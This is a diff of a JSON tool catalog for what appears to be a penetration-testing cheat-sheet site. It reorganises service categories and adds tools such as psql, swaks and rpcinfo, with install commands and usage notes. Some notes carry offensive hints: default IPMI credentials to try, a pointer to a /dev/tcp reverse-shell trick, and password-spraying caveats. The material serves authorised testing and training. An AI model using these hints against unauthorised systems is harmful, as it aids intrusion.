          "bind9-dnsutils (dnsutils on older releases); `sudo apt install bind9-dnsutils`",
          "Kali / Linux",
          "user",
          "AXFR only works if the server allows zone transfer.",
-         "Troubleshooting, Directory & Virtual Host Enumeration, DNS, Active Directory"
+         "Troubleshooting, Directory & Virtual Host Enumeration, DNS, SMTP, Active Directory"
         ],
         [
          "**dnsenum**",
@@ -23606,13 +26358,22 @@
          "Nmap"
         ],
         [
+         "**host**",
+         "`host`",
+         "bind9-dnsutils; `sudo apt install bind9-dnsutils`",
+         "Kali / Linux",
+         "user",
+         "Lightweight resolver query; use dig when you need the full answer section.",
+         "SMTP, Windows Privilege Escalation"
+        ],
+        [
          "**ipmitool**",
          "`ipmitool`",
          "ipmitool; `sudo apt install ipmitool`",
          "Kali / Linux",
          "user",
          "Not installed on the audit host. Default credentials (ADMIN/ADMIN, root/calvin) are worth one attempt on IPMI 2.0.",
-         "Other Services"
+         "IPMI"
         ],
         [
          "**linPEAS**",
@@ -23630,7 +26391,16 @@
          "Kali / Linux",
          "user with database credentials",
          "MariaDB and MySQL clients differ in some flags; --protocol=TCP forces the network path.",
-         "Other Services"
+         "Databases"
+        ],
+        [
+         "**mysqldump**",
+         "`mysqldump`",
+         "default-mysql-client; `sudo apt install default-mysql-client`",
+         "Kali / Linux",
+         "user with database credentials",
+         "Requires SELECT and LOCK TABLES for a consistent dump; --single-transaction avoids locking InnoDB.",
+         "Databases"
         ],
         [
          "**Nmap**",
@@ -23639,7 +26409,16 @@
          "Kali / Linux",
          "user; root for -sS, -sU, -O and most NSE scripts",
          "Checked on 7.99. --script names must exist in /usr/share/nmap/scripts.",
-         "Troubleshooting, Nmap, FTP, SSH, SMB, DNS, Other Services, HTTP & HTTPS, Active Directory, Tunneling & Pivoting"
+         "Troubleshooting, Nmap, FTP, SSH, SMB, DNS, NFS, SMTP, SNMP, Databases, RDP, WinRM, IPMI, HTTP & HTTPS, Active Directory, Tunneling & Pivoting"
+        ],
+        [
+         "**Node.js**",
+         "`node`",
+         "nodejs; `sudo apt install nodejs`",
+         "Kali / Linux",
+         "user",
+         "The inspector client ships with Node; the remote target must expose --inspect.",
+         "Debug Ports"
         ],
         [
          "**onesixtyone**",
@@ -23648,7 +26427,7 @@
          "Kali / Linux",
          "user",
          "UDP only; does not traverse a SOCKS proxy.",
-         "Other Services"
+         "SNMP"
         ],
         [
          "**pspy**",
@@ -23660,13 +26439,31 @@
          "Linux Privilege Escalation"
         ],
         [
+         "**psql**",
+         "`psql`",
+         "postgresql-client; `sudo apt install postgresql-client`",
+         "Kali / Linux",
+         "user with database credentials",
+         "Version mismatch with the server is usually tolerated; -d is required by some configurations.",
+         "Databases"
+        ],
+        [
+         "**rpcinfo**",
+         "`rpcinfo`",
+         "rpcbind; `sudo apt install rpcbind`",
+         "Kali / Linux",
+         "user",
+         "Queries the portmapper; the server may hide programs behind a firewall even when 111 is open.",
+         "NFS"
+        ],
+        [
          "**showmount**",
          "`showmount`",
          "nfs-common; `sudo apt install nfs-common`",
          "Kali / Linux",
          "user",
          "-e lists exports; mounting needs root and the matching nfs kernel module.",
-         "Other Services, Linux Privilege Escalation"
+         "NFS, Linux Privilege Escalation"
         ],
         [
          "**smtp-user-enum**",
@@ -23675,7 +26472,7 @@
          "Kali / Linux",
          "user",
          "VRFY/RCPT/EXPN support depends on the server; modern MTAs usually refuse all three.",
-         "Other Services"
+         "SMTP"
         ],
         [
          "**snmpwalk**",
@@ -23684,7 +26481,25 @@
          "Kali / Linux",
          "user",
          "Needs the community string; v1/v2c flags differ from v3 (-v 3 -l authPriv).",
-         "Other Services"
+         "SNMP"
+        ],
+        [
+         "**sqsh**",
+         "`sqsh`",
+         "sqsh; `sudo apt install sqsh`",
+         "Kali / Linux",
+         "user with database credentials",
+         "FreeTDS client for MSSQL; -h suppresses headers and keeps output copy-friendly.",
+         "Databases"
+        ],
+        [
+         "**swaks**",
+         "`swaks`",
+         "swaks; `sudo apt install swaks`",
+         "Kali / Linux",
+         "user with mail credentials for authenticated tests",
+         "Supports STARTTLS and implicit TLS; port 465 needs -tls-on-connect.",
+         "SMTP"
         ],
         [
          "**tcpdump**",
@@ -23723,7 +26538,7 @@
          "Kali / Linux",
          "user; root for psexec, smbserver and ntlmrelayx (ports 445/80)",
          "Kali and Debian install impacket-<module> wrappers; a source checkout or upstream pip install gives <module>.py. The arguments are identical.",
-         "Other Services, Shells & File Transfer, Active Directory, BloodHound, Bleeding Edge Vulnerabilities, Post-Exploitation & Lateral Movement, Windows Privilege Escalation"
+         "NFS, Databases, RDP, Shells & File Transfer, Active Directory, BloodHound, Bleeding Edge Vulnerabilities, Post-Exploitation & Lateral Movement, Windows Privilege Escalation"
         ],
         [
          "**NetExec**",
@@ -23732,7 +26547,7 @@
          "Kali / Linux",
          "user; admin on the target for Pwn3d!",
          "Checked on 1.5.1. CrackMapExec (cme) is deprecated but still installs and takes the same arguments; prefer nxc.",
-         "SMB, Shells & File Transfer, Active Directory, BloodHound, Bleeding Edge Vulnerabilities, Post-Exploitation & Lateral Movement, Windows Privilege Escalation, Passwords & Hashes, Tunneling & Pivoting"
+         "SMB, NFS, SNMP, WinRM, Shells & File Transfer, Active Directory, BloodHound, Bleeding Edge Vulnerabilities, Post-Exploitation & Lateral Movement, Windows Privilege Escalation, Passwords & Hashes, Tunneling & Pivoting"
         ],
         [
          "**rpcclient**",
@@ -23936,7 +26751,7 @@
          "Kali / Linux",
          "user",
          "No default timeout: add --max-time on anything that can hang. -I is HEAD and behaves differently from a GET.",
-         "Troubleshooting, Directory & Virtual Host Enumeration, FTP, HTTP & HTTPS, Shells & File Transfer, Tunneling & Pivoting"
+         "Troubleshooting, Directory & Virtual Host Enumeration, FTP, WinRM, Debug Ports, HTTP & HTTPS, Shells & File Transfer, Tunneling & Pivoting"
         ],
         [
          "**feroxbuster**",
@@ -23999,7 +26814,7 @@
          "Kali / Linux",
          "user",
          "Checked on 3.6.3. s_client needs </dev/null and -servername for SNI; without the redirect the pipe to x509 hangs.",
-         "HTTP & HTTPS, Linux Privilege Escalation"
+         "SMTP, HTTP & HTTPS, Linux Privilege Escalation"
         ],
         [
          "**sslscan**",
@@ -24092,7 +26907,7 @@
          "Kali / Linux",
          "user (GPU drivers for GPU mode)",
          "Rule files ship in hashcat-data and the set differs by release: best64.rule is absent on the audit host while other rules are present. Check ls /usr/share/hashcat/rules before using -r.",
-         "Active Directory, Passwords & Hashes"
+         "IPMI, Active Directory, Passwords & Hashes"
         ],
         [
          "**hashid**",
@@ -24110,7 +26925,7 @@
          "Kali / Linux",
          "user",
          "Rate limits and account lockout are real; check the password policy before spraying.",
-         "Passwords & Hashes"
+         "Databases, RDP, Passwords & Hashes"
         ],
         [
          "**Inveigh**",
@@ -24221,7 +27036,7 @@
          "Kali / Linux",
          "user with WinRM access",
          "Needs 5985/5986 and the account in Remote Management Users or Administrators.",
-         "Other Services, Active Directory, Post-Exploitation & Lateral Movement"
+         "RDP, WinRM, Active Directory, Post-Exploitation & Lateral Movement"
         ],
         [
          "**FreeRDP**",
@@ -24230,7 +27045,7 @@
          "Kali / Linux",
          "user",
          "Kali now ships the FreeRDP 3 binary; /cert:ignore and /dynamic-resolution replaced the old /sec:tls flags.",
-         "Other Services"
+         "RDP"
         ],
         [
          "**FRP**",
@@ -24320,7 +27135,7 @@
          "Kali / Linux",
          "user",
          "First start initialises the database and can take minutes. The exam rules restrict mass scanners and Metasploit modules — read them first.",
-         "Exploit Research & Payload Handling, Bleeding Edge Vulnerabilities, Windows Privilege Escalation, Tunneling & Pivoting"
+         "RDP, IPMI, Exploit Research & Payload Handling, Bleeding Edge Vulnerabilities, Windows Privilege Escalation, Tunneling & Pivoting"
         ],
         [
          "**msfvenom**",
@@ -24347,7 +27162,7 @@
          "Kali / Linux",
          "user; root to bind low ports",
          "OpenBSD netcat has no -e; use mkfifo or the bash /dev/tcp trick. -w sets a timeout.",
-         "Troubleshooting, FTP, Other Services, Exploit Research & Payload Handling, Shells & File Transfer, Tunneling & Pivoting"
+         "Troubleshooting, FTP, SMTP, Debug Ports, Exploit Research & Payload Handling, Shells & File Transfer, Tunneling & Pivoting"
         ],
         [
          "**netstat**",
@@ -24356,7 +27171,7 @@
          "Kali / Linux and Windows",
          "user for basic listing; root/System for owning PIDs",
          "Legacy tool; ss and Get-NetTCPConnection are preferred where available.",
-         "Windows Privilege Escalation, Tunneling & Pivoting"
+         "WinRM, Debug Ports, Windows Privilege Escalation, Tunneling & Pivoting"
         ],
         [
          "**OpenSSH client**",
@@ -24365,7 +27180,7 @@
          "Kali / Linux",
          "user",
          "-o PreferredAuthentications=none is the fast way to list allowed methods.",
-         "SSH, Tunneling & Pivoting"
+         "SSH, NFS, Tunneling & Pivoting"
         ],
         [
          "**Plink**",
@@ -24392,7 +27207,7 @@
          "Kali / Linux",
          "user",
          "python3 -m http.server is the transfer server; the pty module gives a stable shell.",
-         "Shells & File Transfer, Active Directory, BloodHound, Bleeding Edge Vulnerabilities, Linux Privilege Escalation, Tunneling & Pivoting"
+         "SMTP, RDP, Shells & File Transfer, Active Directory, BloodHound, Bleeding Edge Vulnerabilities, Linux Privilege Escalation, Tunneling & Pivoting"
         ],
         [
          "**rlwrap**",
@@ -24437,7 +27252,7 @@
          "Kali / Linux",
          "user",
          "Local copy of Exploit-DB; searchsploit -u updates it. Paths in old exploits are usually wrong for your target.",
-         "FTP, Exploit Research & Payload Handling, Linux Privilege Escalation, Windows Privilege Escalation"
+         "FTP, SMTP, Exploit Research & Payload Handling, Linux Privilege Escalation, Windows Privilege Escalation"
         ],
         [
          "**socat**",
@@ -24455,7 +27270,7 @@
          "Kali / Linux",
          "user",
          "Flags checked against the build host; -p needs privileges to see every process.",
-         "Troubleshooting, Linux Privilege Escalation, Tunneling & Pivoting"
+         "Troubleshooting, Debug Ports, Linux Privilege Escalation, Tunneling & Pivoting"
         ],
         [
          "**ssh-keygen**",
@@ -24656,7 +27471,7 @@
          "Windows",
          "user; admin for account and group changes",
          "net user/group/localgroup are local; net rpc ... on Kali is Samba's client, a different tool with the same name.",
-         "Active Directory, BloodHound, Windows Privilege Escalation"
+         "RDP, WinRM, Active Directory, BloodHound, Windows Privilege Escalation"
         ],
         [
          "**netsh**",
@@ -24710,7 +27525,7 @@
          "Windows",
          "user; admin for HKLM writes",
          "Use reg query/save/export; PowerShell's HKLM:\\ paths are a different syntax and do not mix with reg.exe arguments.",
-         "Windows Privilege Escalation"
+         "RDP, Windows Privilege Escalation"
         ],
         [
          "**Rubeus**",
@@ -24728,7 +27543,7 @@
          "Windows",
          "local administrator for create/config/start",
          "Quote the binPath value: sc create svc binPath= \"cmd /c ...\" needs the space after the equals sign.",
-         "Windows Privilege Escalation"
+         "RDP, Windows Privilege Escalation"
         ],
         [
          "**schtasks**",
@@ -24896,6 +27711,10 @@
    "label": "MSSQL"
   },
   {
+   "id": "postgres",
+   "label": "PostgreSQL"
+  },
+  {
    "id": "rdp",
    "label": "RDP"
   },
@@ -25007,9 +27826,9 @@
    "icon": "📡",
    "order": 30,
    "description": "One page per service: detect it, try anonymous access, enumerate it, exploit the misconfiguration and record the result.",
-   "pageCount": 5,
-   "stepCount": 68,
-   "commandCount": 69
+   "pageCount": 12,
+   "stepCount": 118,
+   "commandCount": 125
   },
   {
    "id": "web",
